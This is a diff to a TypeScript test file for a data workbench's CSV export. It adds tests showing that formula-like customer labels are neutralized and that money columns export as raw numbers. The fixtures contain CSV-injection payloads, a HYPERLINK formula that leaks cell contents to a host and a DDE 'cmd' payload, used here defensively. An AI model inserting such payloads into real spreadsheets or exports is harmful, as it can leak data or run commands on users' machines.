@@ -26,12 +26,19 @@ import {
   DEFAULT_RUNTIME_LIMITS,
   MemoryViewStore,
   ViewEngine,
+  type DataViewDefinition,
+  type OptionSource,
   type RecordData,
   type RuntimeLimits,
   type ViewSource,
 } from '../src/index.js';
 import { DataWorkbench } from '../src/ui/index.js';
-import { ordersDefinition, testSource, resourcesOf } from './fixtures.js';
+import {
+  ordersDefinition,
+  recordConfig,
+  testSource,
+  resourcesOf,
+} from './fixtures.js';
 import { mine, setup } from './fixtures/ui.js';
 
 afterEach(() => {
@@ -274,6 +281,160 @@ describe('DataWorkbench export', () => {
     );
     expect(await exported({ exportNeutralizeFormulas: false })).toBe(
       '﻿Order,Amount\r\n"=HYPERLINK(""http://x"")",-5\r\n',
+    );
+  });
+
+  it('neutralizes formula labels resolved from numeric reference ids (#8455)', async () => {
+    stubObjectUrls();
+    const base = ordersDefinition();
+    const definition: DataViewDefinition = {
+      ...base,
+      fields: [
+        ...base.fields.map(field =>
+          field.name === 'amount'
+            ? {
+                ...field,
+                numberFormat: { style: 'currency' as const, currency: 'USD' },
+              }
+            : field,
+        ),
+        {
+          name: 'customer',
+          label: 'Customer',
+          kind: 'reference',
+          remote: 'customers',
+        },
+      ],
+    };
+    const names = new Map<number, string>([
+      [42, '=HYPERLINK("https://x/?"&A2,"open")'],
+      [43, "+cmd|' /C calc'!A0"],
+      [44, '-2+3'],
+      [45, '@SUM(A1:A2)'],
+      [46, '-$12.00'],
+    ]);
+    const rows: RecordData[] = [
+      { id: 'o-1', customer: 42, amount: -12 },
+      { id: 'o-2', customer: 43, amount: -1204.5 },
+      { id: 'o-3', customer: 44, amount: 0 },
+      { id: 'o-4', customer: 45, amount: 5 },
+      { id: 'o-5', customer: 46, amount: 10 },
+    ];
+    const customers: OptionSource = {
+      search: () => Promise.resolve({ items: [], nextCursor: null }),
+      resolve: ids =>
+        Promise.resolve(
+          ids.flatMap(id => {
+            const label = typeof id === 'number' ? names.get(id) : undefined;
+            return label ? [{ value: id, label }] : [];
+          }),
+        ),
+    };
+    const onExported = vi.fn();
+    const engine = new ViewEngine({
+      resources: resourcesOf([definition], () =>
+        testSource({
+          paged: vi.fn(() =>
+            Promise.resolve({ total: rows.length, exact: true, list: rows }),
+          ),
+        }),
+      ),
+      store: new MemoryViewStore({
+        instances: [
+          {
+            ...mine,
+            config: recordConfig({
+              table: {
+                columns: [{ field: 'customer' }, { field: 'amount' }],
+              },
+            }),
+          },
+        ],
+      }),
+      optionSource: () => customers,
+    });
+    render(
+      <DataWorkbench
+        engine={engine}
+        definitionId="orders"
+        instanceId="orders-1"
+        record={{ onExported }}
+      />,
+    );
+    await waitFor(() =>
+      expect(screen.getAllByRole('row')).toHaveLength(rows.length + 1),
+    );
+    fireEvent.click(screen.getByRole('button', { name: 'Export' }));
+    const dialog = await screen.findByRole('dialog');
+    fireEvent.click(within(dialog).getByRole('button', { name: 'Export' }));
+    await waitFor(() => expect(onExported).toHaveBeenCalledTimes(1));
+
+    const file = onExported.mock.calls[0][0] as { text: string };
+    expect(file.text).toBe(
+      `\uFEFF${[
+        'Customer,Amount',
+        '"\'=HYPERLINK(""https://x/?""&A2,""open"")",-$12.00',
+        "'+cmd|' /C calc'!A0,\"-$1,204.50\"",
+        "'-2+3,$0.00",
+        "'@SUM(A1:A2),$5.00",
+        "'-$12.00,$10.00",
+      ].join('\r\n')}\r\n`,
+    );
+  });
+
+  it('writes a semantic money column as a raw number beside its currency column', async () => {
+    stubObjectUrls();
+    const base = ordersDefinition();
+    const definition: DataViewDefinition = {
+      ...base,
+      fields: [
+        ...base.fields.map(field =>
+          field.name === 'amount'
+            ? {
+                ...field,
+                numeric: {
+                  type: 'money' as const,
+                  scale: 2,
+                  currencyField: 'currency',
+                },
+              }
+            : field,
+        ),
+        { name: 'currency', label: 'Currency', kind: 'string' },
+      ],
+    };
+    const onExported = vi.fn();
+    const engine = new ViewEngine({
+      resources: resourcesOf([definition], () =>
+        testSource({
+          paged: vi.fn(() =>
+            Promise.resolve({
+              total: 1,
+              exact: true,
+              list: [{ id: 'o-1', amount: -1204.5, currency: 'usd' }],
+            }),
+          ),
+        }),
+      ),
+      store: new MemoryViewStore({ instances: [mine] }),
+    });
+    render(
+      <DataWorkbench
+        engine={engine}
+        definitionId="orders"
+        instanceId="orders-1"
+        record={{ onExported }}
+      />,
+    );
+    await waitFor(() => expect(screen.getAllByRole('row')).toHaveLength(2));
+    fireEvent.click(screen.getByRole('button', { name: 'Export' }));
+    const dialog = await screen.findByRole('dialog');
+    fireEvent.click(within(dialog).getByRole('button', { name: 'Export' }));
+    await waitFor(() => expect(onExported).toHaveBeenCalledTimes(1));
+
+    const file = onExported.mock.calls[0][0] as { text: string };
+    expect(file.text).toBe(
+      '\uFEFFOrder,Amount,Amount (currency)\r\no-1,-1204.5,USD\r\n',
     );
   });
 
